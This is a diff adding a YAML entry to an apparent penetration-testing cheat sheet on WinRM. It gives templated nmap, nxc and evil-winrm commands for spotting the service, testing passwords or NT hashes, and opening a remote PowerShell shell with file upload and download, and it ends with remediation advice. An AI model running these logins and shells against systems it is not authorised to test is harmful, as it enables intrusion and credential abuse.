@@ -1,0 +1,131 @@
+id: winrm
+name: WinRM
+button: WinRM
+ports:
+  - { port: 5985, proto: tcp, default: true, note: HTTP }
+  - { port: 5986, proto: tcp, note: HTTPS }
+aliases: [evil-winrm, wsman, ps-remoting, powershell-remoting]
+category: remote
+os: [windows]
+tags: [login]
+summary: >
+  Remote PowerShell. With a password or an NT hash of a Remote Management User,
+  it is a shell.
+
+about: |
+  Windows Remote Management is remote **PowerShell**. It is on by default on
+  Windows Server 2012 and later, and has to be enabled on Windows 10 and 11.
+
+  It does nothing for you without credentials, but with a password **or an NT
+  hash** of a user in *Remote Management Users* or *Administrators*, `evil-winrm`
+  gives you a PowerShell prompt with built-in upload and download.
+
+how_it_works: |
+  **Beginner trap.** nmap reports 5985 as `http` with a "Not Found" page. That is
+  not a website to brute-force: **5985 + Microsoft-HTTPAPI/2.0 = WinRM**. 5986 is
+  the same over HTTPS.
+
+  | | RDP | WinRM | WMI |
+  |---|---|---|---|
+  | Port | 3389 | **5985** / 5986 | 135 + high port |
+  | You get | Desktop | **PowerShell** | Commands |
+  | Allowed | Remote Desktop Users | **Remote Management Users**, Administrators | Local admin |
+
+  Valid credentials without `(Pwn3d!)` mean the user is not allowed WinRM: try
+  RDP and SMB with them.
+
+auth_modes: [creds, hash]
+
+steps:
+  - id: scan
+    title: Recognise it
+    why: Confirm it is WinRM and not a web server.
+    tags: [scan, banner]
+    tools:
+      - tool: nmap
+        commands:
+          - cmd: "sudo nmap -sV -sC -p 5985,5986 {{target}}{{#outdir}} -oA {{outdir}}/winrm{{/outdir}}"
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} winrm {{target}}"
+            cidr: true
+    output: |
+      5985/tcp open  http  Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+      |_http-title: Not Found                    ← this is WinRM, not a website
+    read_output:
+      - "`Microsoft HTTPAPI httpd 2.0` on 5985 = WinRM"
+
+  - id: test
+    title: Test the credentials
+    why: "`(Pwn3d!)` means you can get a shell."
+    tags: [login, brute]
+    tools:
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} winrm {{target}} {{> nxc_creds}}{{#domain}} -d {{domain}}{{/domain}}"
+            cidr: true
+          - cmd: "{{tool.nxc}} winrm {{target}} {{> nxc_creds}} --local-auth"
+            note: a local account
+    output: |
+      WINRM  10.10.10.5  5985  WEB01  [+] example.lab\alice:Winter2026! (Pwn3d!)   ← shell possible
+    read_output:
+      - "`[+]` without `(Pwn3d!)` = valid but not allowed WinRM"
+    warnings:
+      - type: lockout
+        text: Each failed login counts toward the account's lockout.
+
+  - id: shell
+    title: Get a PowerShell shell
+    why: evil-winrm gives a prompt with upload and download built in.
+    tags: [login, upload, download]
+    tools:
+      - tool: evil-winrm
+        commands:
+          - cmd: "evil-winrm -i {{target}} {{> evilwinrm_creds}}{{^defaultport}} -P {{port}}{{/defaultport}}"
+          - cmd: "evil-winrm -i {{target}} {{> evilwinrm_creds}} -S"
+            note: "-S = SSL, for 5986"
+          - cmd: |-
+              upload {{?localfile}}
+              download {{?remotefile}}
+              menu
+            interactive: true
+            prompt: '*Evil-WinRM* PS>'
+    output: |
+      Evil-WinRM shell v3.7
+      Info: Establishing connection to remote endpoint
+      *Evil-WinRM* PS C:\Users\alice\Documents>     ← PowerShell on the target
+    tables:
+      - title: Inside evil-winrm
+        columns: [Command, Does]
+        rows:
+          - ["`upload /local/file.exe`", "Copy a file to the target (current folder)"]
+          - ["`download C:\\path\\file`", "Copy a file back to you"]
+          - ["`menu`", "Built-in extras (Bypass-4MSI, Invoke-Binary …)"]
+
+troubleshooting:
+  - symptom: "`WinRM::WinRMAuthorizationError`"
+    cause: Valid credentials, but not a Remote Management User
+    fix: Try RDP, SMB and WMI instead
+  - symptom: Connection refused on 5985
+    cause: WinRM not enabled (common on workstations)
+    fix: Check 5986, then other services
+  - symptom: Hangs on 5986
+    cause: You forgot SSL
+    fix: "Add `-S`"
+
+report:
+  findings:
+    - WinRM reachable from the user network
+    - Weak or reused credentials for Remote Management Users
+  remediation: |
+    Limit WinRM to administration networks, prefer HTTPS (5986), and keep the
+    Remote Management Users group small.
+
+see_also: [rdp, wmi, smb]
+sources:
+  - { title: "HackTricks: Pentesting WinRM", url: "https://book.hacktricks.wiki/en/network-services-pentesting/5985-5986-pentesting-winrm.html" }
+  - { title: "evil-winrm", url: "https://github.com/Hackplayers/evil-winrm" }
+
+seo:
+  title: "WinRM Enumeration (Port 5985, 5986): nxc winrm, evil-winrm"
+  description: "WinRM enumeration on port 5985 and 5986: spot it in nmap, check credentials and hashes with nxc winrm (Pwn3d!), and get a PowerShell session with evil-winrm."
